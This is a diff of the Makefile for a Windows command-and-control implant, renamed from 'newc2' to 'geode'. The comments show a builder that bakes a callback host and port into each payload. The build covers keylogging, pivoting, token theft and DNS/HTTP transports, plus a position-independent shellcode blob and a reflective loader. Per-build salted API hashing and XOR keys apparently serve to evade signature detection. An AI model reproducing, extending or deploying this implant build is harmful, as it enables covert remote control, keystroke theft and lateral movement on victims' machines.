@@ -1,12 +1,12 @@
-# new_c2 implant - Windows x64, cross-compiled from Linux with mingw-w64.
+# geode implant - Windows x64, cross-compiled from Linux with mingw-w64.
 # (make's built-in CC=cc means we must assign, not ?=; command line still wins.)
 #
 # The server-side payload builder drives this with BUILD/OUT pointed at an
 # isolated directory and bakes the payload config in through EXTRA_CPPFLAGS,
 # e.g. (no agent identity - the implant registers on its first check-in):
-#   make BUILD=<dir> OUT=<dir>/newc2.exe \
-#        EXTRA_CPPFLAGS='-DNEWC2_HOST="10.0.0.5" -DNEWC2_PORT=4444 -DNEWC2_PAYLOAD_ID=42' \
-#        NEWC2_HASH_SALT=<fresh-random-hex>   (per-build hash/string salt)
+#   make BUILD=<dir> OUT=<dir>/geode.exe \
+#        EXTRA_CPPFLAGS='-DHALITE_HOST="10.0.0.5" -DHALITE_PORT=4444 -DHALITE_PAYLOAD_ID=42' \
+#        HALITE_HASH_SALT=<fresh-random-hex>   (per-build hash/string salt)
 CC           := x86_64-w64-mingw32-gcc
 HOSTCC       ?= cc
 # -fno-tree-loop-distribute-patterns: GCC 16.2 -O2 rewrites pic_memset's
@@ -18,27 +18,27 @@ HOSTCC       ?= cc
 CFLAGS       ?= -O2 -std=c11 -Wall -Wextra -Wno-unused-parameter \
                 -fno-tree-loop-distribute-patterns
 EXTRA_CPPFLAGS ?=
-# NEWC2_NO_CRT: no C runtime in either build — the tolower shims key off
+# HALITE_NO_CRT: no C runtime in either build — the tolower shims key off
 # it (see pic_mem.c).
-CPPFLAGS      = -Isrc -I$(GEN) -DNEWC2_NO_CRT $(EXTRA_CPPFLAGS)
+CPPFLAGS      = -Isrc -I$(GEN) -DHALITE_NO_CRT $(EXTRA_CPPFLAGS)
 # -lgcc last: -nostdlib also drops the compiler runtime, and i386 needs
 # libgcc's 64-bit division helpers (__udivmoddi4 & co) for pic_fmt.c.
 LDLIBS        = -lkernel32 -lws2_32 -ladvapi32 -liphlpapi -lgdi32 -lgcc
 
 BUILD ?= build
-OUT   ?= $(BUILD)/newc2.exe
+OUT   ?= $(BUILD)/geode.exe
 
 SRC = src/main.c src/util.c src/wire.c src/pic_api.c src/pic_alloc.c src/pic_fmt.c \
       src/pic_mem.c src/sleep.c src/transport.c src/http.c src/tcp.c src/dns.c \
       src/tasks.c src/keylog.c src/pivot.c src/bof.c src/dotnet.c src/token.c
 OBJ = $(SRC:src/%.c=$(BUILD)/%.o)
 
-# PIC blob: same sources, compiled -fPIC -DNEWC2_PIC, linked -nostdlib with
+# PIC blob: same sources, compiled -fPIC -DHALITE_PIC, linked -nostdlib with
 # pic_main as the entry, then binified into a manual-map-ready .bin. Objects
 # live in a subdirectory of BUILD so a build-dir wipe (the builder does one
 # per payload) also clears them.
 PIC_BUILD ?= $(BUILD)/pic
-PIC_OUT   ?= $(BUILD)/newc2.bin
+PIC_OUT   ?= $(BUILD)/geode.bin
 PIC_OBJ    = $(SRC:src/%.c=$(PIC_BUILD)/%.o)
 # PIC-only size knob: -Os trims the blob toward the <60 KB target without
 # touching the exe build (CFLAGS keeps -O2 there). No -fdata-sections here:
@@ -48,7 +48,7 @@ PIC_OBJ    = $(SRC:src/%.c=$(PIC_BUILD)/%.o)
 # VirtualAlloc/memset - see tools/blobtest.c). -ffunction-sections stays for
 # --gc-sections code trimming; data is ~15 KB and wholly referenced anyway.
 PIC_OPT ?= -Os
-PIC_CFLAGS = $(CFLAGS) -DNEWC2_PIC -fPIC -ffunction-sections $(PIC_OPT)
+PIC_CFLAGS = $(CFLAGS) -DHALITE_PIC -fPIC -ffunction-sections $(PIC_OPT)
 
 # Per-build hash/string salt. tools/mkhash derives the salted ROR13-64 seed
 # and the XOR key from it and generates $(GEN)/pic_hash.h - the export/module
@@ -56,7 +56,7 @@ PIC_CFLAGS = $(CFLAGS) -DNEWC2_PIC -fPIC -ffunction-sections $(PIC_OPT)
 # src/api_names.def is the single name list both the import table (pic_api.c)
 # and mkhash include, so they cannot drift. The server passes a fresh random
 # salt per payload (builder.cr); 0 keeps local/dev builds deterministic.
-NEWC2_HASH_SALT ?= 0
+HALITE_HASH_SALT ?= 0
 GEN             ?= $(BUILD)/gen
 PIC_HASH_HDR     = $(GEN)/pic_hash.h
 
@@ -78,7 +78,7 @@ pic: $(PIC_OUT)
 pichello: $(PICHELLO_OUT)
 
 # Reflective-loader harness for the pic blob (developer tool; run on
-# Windows: blobtest newc2.bin [run_seconds]).
+# Windows: blobtest geode.bin [run_seconds]).
 blobtest: $(BUILD)/blobtest.exe
 
 # BOF authoring sample (tools/bof_sample.c) compiled the way an author
@@ -108,7 +108,7 @@ $(PIC_BUILD)/%.o: src/%.c $(PIC_HASH_HDR) | $(PIC_BUILD)
 # name list, run with the build salt.
 $(PIC_HASH_HDR): tools/mkhash.c src/api_names.def | $(GEN)
 	$(HOSTCC) -O2 -std=c11 -Wall -Wextra -o $(GEN)/mkhash tools/mkhash.c
-	$(GEN)/mkhash $(NEWC2_HASH_SALT) > $@
+	$(GEN)/mkhash $(HALITE_HASH_SALT) > $@
 
 $(PIC_BUILD)/binify: tools/binify.c | $(BUILD)
 	$(HOSTCC) -O2 -std=c11 -Wall -Wextra -o $@ $<
@@ -122,11 +122,11 @@ $(BUILD)/bof_sample.obj: tools/bof_sample.c src/bof.h | $(BUILD)
 $(BUILD)/boftest.exe: tools/boftest.c src/bof.h | $(BUILD)
 	$(CC) -O2 -std=c11 -Wall -Wextra -Isrc -o $@ $<
 
-$(PIC_OUT): $(PIC_OBJ) $(PIC_BUILD)/binify tools/newc2.ld
+$(PIC_OUT): $(PIC_OBJ) $(PIC_BUILD)/binify tools/geode.ld
 	x86_64-w64-mingw32-ld -shared -e pic_main -nostdlib --gc-sections \
-	    --no-insert-timestamp --script tools/newc2.ld \
-	    -o $(PIC_BUILD)/newc2.so $(PIC_OBJ)
-	$(PIC_BUILD)/binify $(PIC_BUILD)/newc2.so $@
+	    --no-insert-timestamp --script tools/geode.ld \
+	    -o $(PIC_BUILD)/geode.so $(PIC_OBJ)
+	$(PIC_BUILD)/binify $(PIC_BUILD)/geode.so $@
 
 $(PICHELLO_OBJ): tools/pichello.c | $(PIC_BUILD)
 	$(CC) $(CFLAGS) -fPIC -ffunction-sections -fdata-sections -fno-ident \
